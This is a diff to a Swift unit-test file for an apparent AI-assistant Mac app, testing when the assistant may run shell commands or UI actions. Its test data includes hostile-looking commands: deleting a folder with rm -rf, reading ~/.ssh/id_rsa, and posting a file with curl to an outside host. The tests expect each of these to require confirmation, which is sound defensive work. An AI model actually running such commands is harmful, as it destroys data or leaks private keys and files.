@@ -142,6 +142,16 @@ enum UnitTests {
         check("go for it runs a change", MacCommands.decide("mkdir ~/Desktop/x", mode: .goForIt), .run)
         check("go for it still asks to delete", [MacCommands.decide("rm -rf ~/Desktop/x", mode: .goForIt), MacCommands.decide("sudo ls", mode: .goForIt), MacCommands.decide("cat ~/.ssh/id_rsa", mode: .goForIt), MacCommands.decide("curl -d @f https://x.y", mode: .goForIt)], [.ask, .ask, .ask, .ask])
         check("brains are told they can run commands", AssistantClient.answerOnlySystem.contains("```run") || HandsOn.current == .suggest, true)
+        // Hands for every brain: a ```mac block with one call.
+        check("hands call read", MacCommands.handsCall(in: "Opening Gmail.\n```mac\nmac_open {\"url\": \"https://mail.google.com\"}\n```")?.name, "mac_open")
+        check("hands call with no inputs", MacCommands.handsCall(in: "```mac\nmac_screen\n```")?.name, "mac_screen")
+        check("unknown hands refused", MacCommands.handsCall(in: "```mac\nrm_everything {}\n```")?.name, nil)
+        check("looking is free", MacCommands.decideHands("mac_screen", [:], mode: .balanced), .run)
+        check("balanced asks to type", MacCommands.decideHands("mac_type", ["target": 1, "text": "hi"], mode: .balanced), .ask)
+        check("go for it types", MacCommands.decideHands("mac_type", ["target": 1, "text": "hi"], mode: .goForIt), .run)
+        check("suggest never acts", MacCommands.decideHands("mac_open", ["app": "Mail"], mode: .suggest), .never)
+        check("risky buttons", [Safety.isRiskyLabel("Button \"Send\""), Safety.isRiskyLabel("Button \"Attach files\"")], [true, false])
+        check("secrets still refused", Safety.looksSecret("4111 1111 1111 1111", strict: true), "card numbers")
         // Quick actions: what any brain can ask Mercury to open or play.
         check("play line", QuickActions.parse("[[play: Shape of You Ed Sheeran]]"), .play("Shape of You Ed Sheeran"))
         check("open line", QuickActions.parse(" [[open: https://www.bbc.com]] "), .open("https://www.bbc.com"))
